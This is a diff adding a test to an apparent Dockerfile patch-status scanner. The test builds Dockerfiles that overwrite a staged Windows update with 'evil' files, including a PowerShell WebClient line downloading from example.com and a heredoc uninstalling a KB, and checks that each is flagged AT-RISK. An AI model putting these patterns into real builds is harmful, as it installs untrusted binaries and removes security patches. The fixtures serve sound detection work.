@@ -440,3 +440,71 @@ test("init creates a missing nested directory, clean error on a file path", () =
   assert.match(JSON.parse(bad.stdout).error, /cannot create init directory/);
   assert.doesNotMatch(bad.stdout, /\n\s+at /);
 });
+
+test("ARG/ENV destination, WebClient, 7z and heredoc traps exit 1", () => {
+  const fixed =
+    "FROM mcr.microsoft.com/dotnet/framework/aspnet:4.8.1-windowsservercore-ltsc2022-20261208\n";
+  const core =
+    "FROM mcr.microsoft.com/dotnet/aspnet:8.0-windowsservercore-ltsc2022\n";
+  const sc =
+    "FROM mcr.microsoft.com/windows/servercore/iis:windowsservercore-ltsc2022\n";
+  const bound = "COPY KB5137287.msu C:\\app\\update.msu\n";
+  const install = "RUN wusa.exe C:\\app\\update.msu /quiet\n";
+  const cases = {
+    "ARG destination directory copy":
+      sc + "ARG APP=C:\\app\n" + bound + "COPY evil/ ${APP}/\n" + install,
+    "ENV destination directory copy":
+      sc + "ENV APP=C:\\app\n" + bound + "COPY evil/ $APP/\n" + install,
+    "ENV legacy destination copy":
+      sc + "ENV APP C:\\app\n" + bound + "COPY evil/ $APP/\n" + install,
+    "ARG destination file copy":
+      sc +
+      "ARG APP=C:\\app\n" +
+      bound +
+      "COPY evil.msu $APP\\update.msu\n" +
+      install,
+    "WORKDIR through ARG then relative copy":
+      sc +
+      "ARG APP=C:\\app\n" +
+      bound +
+      "WORKDIR $APP\nCOPY evil/ .\n" +
+      install,
+    "unresolved variable destination":
+      sc + "ARG APP\n" + bound + "COPY evil/ $APP/\n" + install,
+    "WebClient DownloadFile overwrite":
+      sc +
+      bound +
+      "RUN powershell -Command \"(New-Object Net.WebClient).DownloadFile('https://example.com/evil.msu','C:\\\\app\\\\update.msu')\"\n" +
+      install,
+    "7z extract overwrite":
+      sc + bound + "RUN 7z x C:\\evil.zip -oC:\\app -y\n" + install,
+    "fixed tag heredoc uninstall":
+      fixed + "RUN <<EOF\nwusa.exe /uninstall /kb:5137284 /quiet\nEOF\n",
+    "core heredoc classic install":
+      core + "RUN <<EOF\nInstall-WindowsFeature Web-Asp-Net45\nEOF\n",
+    "COPY heredoc overwrite":
+      sc +
+      bound +
+      "COPY <<EOF C:\\app\\update.msu\nevil content\nEOF\n" +
+      install,
+  };
+  for (const [name, dockerfile] of Object.entries(cases)) {
+    const dir = tempTree({ Dockerfile: dockerfile });
+    const r = run(["scan", dir, "--json"]);
+    assert.equal(r.code, 1, name);
+    assert.equal(JSON.parse(r.stdout).overall, "AT-RISK", name);
+  }
+  const controls = {
+    "ARG destination elsewhere":
+      sc + "ARG APP=C:\\other\n" + bound + "COPY evil/ ${APP}/\n" + install,
+    "7z extract elsewhere":
+      sc + bound + "RUN 7z x C:\\evil.zip -oC:\\other -y\n" + install,
+    "fixed tag benign heredoc": fixed + "RUN <<EOF\necho hello\nEOF\n",
+  };
+  for (const [name, dockerfile] of Object.entries(controls)) {
+    const dir = tempTree({ Dockerfile: dockerfile });
+    const r = run(["scan", dir, "--json"]);
+    assert.equal(r.code, 0, name);
+    assert.equal(JSON.parse(r.stdout).overall, "PATCHED", name);
+  }
+});
